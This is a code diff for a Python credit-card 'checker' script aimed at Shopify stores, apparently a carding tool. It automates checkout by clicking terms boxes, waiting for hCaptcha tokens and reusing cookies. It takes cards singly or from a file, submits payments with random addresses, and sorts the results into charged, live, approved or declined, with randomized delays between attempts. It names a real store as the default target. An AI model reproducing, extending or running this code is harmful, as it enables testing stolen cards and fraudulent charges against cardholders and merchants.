@@ -860,11 +860,9 @@ class ShopifyChecker:
             opts.add_argument("--disable-gpu")
             opts.add_argument("--window-size=1920,1080")
             opts.add_argument(f"--user-agent={self.headers.get('user-agent','')}")
-            # use existing cookies
             driver = webdriver.Chrome(options=opts)
             driver.get(checkout_url)
 
-            # 1) try terms checkbox
             try:
                 WebDriverWait(driver, 15).until(
                     EC.presence_of_element_located((By.CSS_SELECTOR, "input[type='checkbox']"))
@@ -883,7 +881,6 @@ class ShopifyChecker:
             except Exception:
                 pass
 
-            # 2) try accept/continue buttons
             try:
                 btns = driver.find_elements(By.CSS_SELECTOR,
                     "button[type='submit'], button:contains('Accept'), button:contains('Continue')")
@@ -896,7 +893,6 @@ class ShopifyChecker:
             except Exception:
                 pass
 
-            # 3) wait for hCaptcha token
             for _ in range(30):
                 try:
                     ta = driver.find_element(By.CSS_SELECTOR, "textarea[name='h-captcha-response']")
@@ -907,7 +903,6 @@ class ShopifyChecker:
                     pass
                 time.sleep(1)
 
-            # grab cookies back to http session
             try:
                 for c in driver.get_cookies():
                     try:
@@ -928,7 +923,6 @@ class ShopifyChecker:
         import copy
         payload = copy.deepcopy(original_payload)
         try:
-            # try selenium first
             if _SELENIUM_OK:
                 self._solve_with_selenium(self.checkout_url)
 
@@ -1128,3 +1122,188 @@ class ShopifyChecker:
             return ("ERROR", "no_session_token")
 
         if not self.payment_method_identifier:
+            fail("No paymentMethodIdentifier — shop doesn't expose direct card gateway")
+            return ("GATEWAY_UNAVAILABLE", "NO_PAYMENT_METHOD_IDENTIFIER")
+
+        vault_id = self.vault_card(cc_details)
+        if not vault_id:
+            fail("Card vaulting failed")
+            return ("ERROR", "vault_failed")
+
+        address = self.get_random_address()
+        result  = self.submit_for_completion(vault_id, address, card_number=cc_details.split('|')[0])
+
+        print()
+        print(color("  ─── Last API Responses ──────────────────────────", CYAN))
+        for i, line in enumerate(self._last_responses, 1):
+            print(color(f"  [{i}] {line}", DIM))
+        print(color("  ─────────────────────────────────────────────────", CYAN))
+        print()
+
+        if isinstance(result, dict) and '__reject__' in result:
+            code = result['__reject__']
+            if code == 'PAYMENTS_PROPOSED_GATEWAY_UNAVAILABLE':
+                fail(f"GATEWAY_UNAVAILABLE  │  {cc_details}  │  {code}")
+                return ("GATEWAY_UNAVAILABLE", code)
+            if code == 'WAITING_PENDING_TERMS':
+                warn(f"TERMS_REQUIRED  │  {cc_details}  │  site requires terms acceptance")
+                return ("GATEWAY_UNAVAILABLE", "WAITING_PENDING_TERMS")
+            if code == 'CAPTCHA_REQUIRED':
+                warn(f"CAPTCHA  │  {cc_details}  │  site requires hCaptcha")
+                return ("CAPTCHA", code)
+            if code in CCN_LIVE_CODES:
+                ok(f"CCN_LIVE  │  {cc_details}  │  {code}")
+                return ("CCN_LIVE", code)
+            if code in APPROVAL_CODES:
+                warn(f"APPROVED  │  {cc_details}  │  {code}")
+                return ("APPROVED", code)
+            fail(f"DECLINED  │  {cc_details}  │  {code}")
+            return ("DECLINED", code)
+
+        if not result:
+            fail(f"ERROR  │  {cc_details}  │  no receipt")
+            return ("ERROR", "no_receipt")
+
+        receipt_id = result
+        info(f"Receipt received: {receipt_id} — polling...")
+        status, rid, detail = self._poll_receipt(receipt_id)
+
+        if status == "CHARGED":
+            token = detail.get('token', '') if isinstance(detail, dict) else ''
+            order_id = ''
+            if isinstance(detail, dict):
+                oi = detail.get('orderIdentity') or {}
+                order_id = oi.get('id', '') if isinstance(oi, dict) else ''
+            ok(f"CHARGED  │  {cc_details}  │  receipt={rid} order={order_id} token={token[:16]}")
+            return ("CHARGED", f"{rid} order={order_id}")
+
+        elif status == "DECLINED":
+            if isinstance(detail, dict):
+                code = detail.get('code', 'UNKNOWN')
+                msg  = detail.get('msg', '')
+                live = classify_ccn_live(code)
+                if live:
+                    ok(f"CCN_LIVE  │  {cc_details}  │  {code}")
+                    return ("CCN_LIVE", f"{code} | {msg}")
+                fail(f"DECLINED  │  {cc_details}  │  {code} — {msg}")
+                return ("DECLINED", f"{code} | {msg}")
+            fail(f"DECLINED  │  {cc_details}  │  {detail}")
+            return ("DECLINED", str(detail))
+
+        elif status == "CAPTCHA":
+            code = detail.get('code', '') if isinstance(detail, dict) else ''
+            warn(f"CAPTCHA  │  {cc_details}  │  {code}")
+            return ("CAPTCHA", code)
+
+        elif status == "ACTION_REQUIRED":
+            action = detail.get('action') or {} if isinstance(detail, dict) else {}
+            redirect_url = ""
+            if isinstance(action, dict):
+                redirect_url = action.get('url') or action.get('offsiteRedirect') or ""
+            if redirect_url and self._try_3ds_http(redirect_url):
+                ok(f"CHARGED (3DS)  │  {cc_details}")
+                return ("CHARGED", f"3ds {redirect_url[:60]}")
+            warn(f"3DS_REQUIRED  │  {cc_details}  │  {redirect_url[:80]}")
+            return ("PENDING", f"3ds {redirect_url[:120]}")
+
+        elif status == "PENDING":
+            warn(f"PENDING  │  {cc_details}  │  {detail}")
+            return ("PENDING", str(detail))
+
+        else:
+            fail(f"ERROR  │  {cc_details}  │  {detail}")
+            return ("ERROR", str(detail))
+
+
+def _usage():
+    print("""
+USAGE:
+    python3 shopify_checker.py -c "4111111111111111|12|2029|123" -u https://shop.com
+    python3 shopify_checker.py -f cards.txt -u https://shop.com
+
+OPTIONS:
+    -c CARD   single card (number|month|year|cvv)
+    -f FILE   cards file
+    -u URL    target shopify store (default: https://obliphica.com)
+    -d        save debug checkout html
+    -v        verbose logging
+    -h        help
+""")
+
+
+def main():
+    print(BANNER)
+    argv = sys.argv[1:]
+    base_url    = "https://obliphica.com"
+    single_card = None
+    card_file   = None
+    save_debug  = False
+    verbose     = False
+
+    i = 0
+    while i < len(argv):
+        a = argv[i]
+        if a in ('-u', '--url') and i + 1 < len(argv):
+            base_url = argv[i + 1]; i += 2
+        elif a in ('-c', '--card') and i + 1 < len(argv):
+            single_card = argv[i + 1]; i += 2
+        elif a in ('-f', '--file') and i + 1 < len(argv):
+            card_file = argv[i + 1]; i += 2
+        elif a in ('-d', '--debug'):
+            save_debug = True; i += 1
+        elif a in ('-v', '--verbose'):
+            verbose = True; i += 1
+        elif a in ('-h', '--help'):
+            _usage(); return 0
+        else:
+            i += 1
+
+    if not single_card and not card_file:
+        _usage(); return 1
+
+    if single_card:
+        cards = [single_card]
+    else:
+        if not os.path.exists(card_file):
+            fail(f"cards file not found: {card_file}")
+            return 1
+        cards = [l.strip() for l in open(card_file, encoding='utf-8') if l.strip() and not l.startswith('#')]
+        if not cards:
+            fail("no cards loaded")
+            return 1
+
+    info(f"Target : {base_url}")
+    info(f"Cards  : {len(cards)}")
+    print()
+
+    counts = {}
+    for idx, cc in enumerate(cards, 1):
+        print(color(f"── [{idx}/{len(cards)}] ──────────────────────────────", CYAN))
+        checker = ShopifyChecker(base_url=base_url, save_debug=save_debug)
+        checker._verbose = verbose
+        try:
+            cat, detail = checker.run(cc)
+        except KeyboardInterrupt:
+            warn("interrupted by user")
+            break
+        except Exception as e:
+            fail(f"EXCEPTION: {e}")
+            cat, detail = "ERROR", str(e)[:120]
+        counts[cat] = counts.get(cat, 0) + 1
+        try:
+            save_result(cat, f"{cc} | {detail}")
+        except Exception:
+            pass
+        print()
+        time.sleep(random.uniform(0.8, 2.0))
+
+    print(color("═" * 60, CYAN))
+    print(color("  SUMMARY", BOLD + CYAN))
+    for k, v in sorted(counts.items(), key=lambda x: -x[1]):
+        print(f"  {k:<22} {v}")
+    print(color("═" * 60, CYAN))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
